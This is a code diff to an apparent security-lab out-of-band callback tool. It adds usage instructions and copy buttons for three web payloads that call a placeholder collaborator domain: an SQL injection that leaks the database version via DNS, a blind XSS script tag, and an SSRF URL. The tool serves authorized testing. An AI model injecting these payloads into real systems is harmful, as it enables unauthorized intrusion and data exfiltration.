@@ -10,6 +10,24 @@
   <p style="color:#555;font-size:15px;margin:8px 0 24px;">OOB payloads now use a real generated domain — works in this lab.</p>
 
   <!-- Generate Payload -->
+  
+  <!-- HOW TO USE -->
+  <div style="background:#eff6ff;color:#111827;border:2px solid #2563eb;border-radius:12px;padding:18px 18px 14px;margin:0 0 22px;">
+    <h2 style="font-size:19px;font-weight:800;margin:0 0 10px;color:#111827;">📖 How to Use the Collaborator</h2>
+    <ol style="margin:0 0 12px 18px;line-height:1.9;font-size:14px;">
+      <li><b>1. Click <span style="background:#f97316;color:#fff;padding:2px 8px;border-radius:6px;">New</span></b> below — it creates a unique payload domain just for you, e.g. <code>abc123…oob.127.0.0.1</code></li>
+      <li><b>2. Click <span style="background:#e5e7eb;padding:2px 8px;border-radius:6px;">Copy</span></b> to copy that domain.</li>
+      <li><b>3. Paste it into the vulnerable field</b> — see the 3 examples below. This makes the target server call <i>back</i> to us.</li>
+      <li><b>4. Watch Interactions below.</b> This page polls every 5s. If the target is vulnerable, a DNS or HTTP hit appears here with its IP + time. No hit = not vulnerable (or blocked).</li>
+    </ol>
+    <div style="display:flex;flex-direction:column;gap:8px;">
+      <div style="background:#fff;border:1px solid #cbd5e1;border-radius:8px;padding:10px 12px;font-size:13px;"><b>SQLi (OOB):</b> <code id="ex-sqli" style="word-break:break-all;">' AND (SELECT LOAD_FILE(CONCAT('\\\\', (SELECT @@version), '.YOUR-DOMAIN-HERE', '\\test')))--</code> <button onclick="copyExample('ex-sqli')" style="float:right;background:#111827;color:#fff;border:none;border-radius:6px;padding:5px 10px;cursor:pointer;font-weight:700;">Copy</button></div>
+      <div style="background:#fff;border:1px solid #cbd5e1;border-radius:8px;padding:10px 12px;font-size:13px;"><b>XSS (blind):</b> <code id="ex-xss" style="word-break:break-all;">&lt;script src="http://YOUR-DOMAIN-HERE/x.js"&gt;&lt;/script&gt;</code> <button onclick="copyExample('ex-xss')" style="float:right;background:#111827;color:#fff;border:none;border-radius:6px;padding:5px 10px;cursor:pointer;font-weight:700;">Copy</button></div>
+      <div style="background:#fff;border:1px solid #cbd5e1;border-radius:8px;padding:10px 12px;font-size:13px;"><b>SSRF:</b> <code id="ex-ssrf" style="word-break:break-all;">http://YOUR-DOMAIN-HERE/test</code> <button onclick="copyExample('ex-ssrf')" style="float:right;background:#111827;color:#fff;border:none;border-radius:6px;padding:5px 10px;cursor:pointer;font-weight:700;">Copy</button></div>
+    </div>
+    <p style="margin:12px 0 0;font-size:13px;color:#374151;">⚠️ <b>Only test targets you own / are authorized to test.</b> Tip: after clicking <b>New</b>, the examples auto-fill with your real domain.</p>
+  </div>
+
   <h2 style="font-size:22px;font-weight:800;margin:0 0 10px;color:#fff;">Generate Payload</h2>
   <div style="background:#0b0b0b;border:2px solid #111;border-radius:12px;padding:18px 18px 16px;">
     <div style="display:flex;justify-content:space-between;align-items:center;gap:12px;flex-wrap:wrap;">
@@ -64,6 +82,7 @@ async function newPayload(){
   document.getElementById('poll-status').textContent = 'Polling every 5s…';
   pollTimer = setInterval(poll, 5000);
   poll();
+  fillExamples();
   loadServers();
 }
 async function poll(){
@@ -80,6 +99,18 @@ async function poll(){
       return '<div style="background:#fff;color:#111827;border:1.5px solid #111;border-radius:12px;padding:14px;"><b>' + esc(i.interaction_type || i.interaction_type_code || 'hit') + '</b> &nbsp; <span style="color:#374151;">' + esc(i.source_ip || '') + ' · ' + esc(i.timestamp || '') + '</span><div style="font-family:monospace;font-size:13px;word-break:break-all;margin-top:6px;">' + esc(i.dns_query_name || i.http_path || '') + '</div></div>';
     }).join('');
   }catch(e){ document.getElementById('poll-status').textContent = 'Poll error: ' + e; }
+}
+function copyExample(id){
+  let txt = document.getElementById(id).textContent;
+  if(cur && cur.domain) txt = txt.replaceAll('YOUR-DOMAIN-HERE', cur.domain);
+  navigator.clipboard.writeText(txt).then(()=>alert('Example copied! Paste it into the vulnerable field.'));
+}
+function fillExamples(){
+  if(!cur || !cur.domain) return;
+  ['ex-sqli','ex-xss','ex-ssrf'].forEach(id => {
+    const el = document.getElementById(id); if(!el) return;
+    el.textContent = el.textContent.replaceAll('YOUR-DOMAIN-HERE', cur.domain);
+  });
 }
 function copyPayload(){
   const t = document.getElementById('payload-text').textContent;
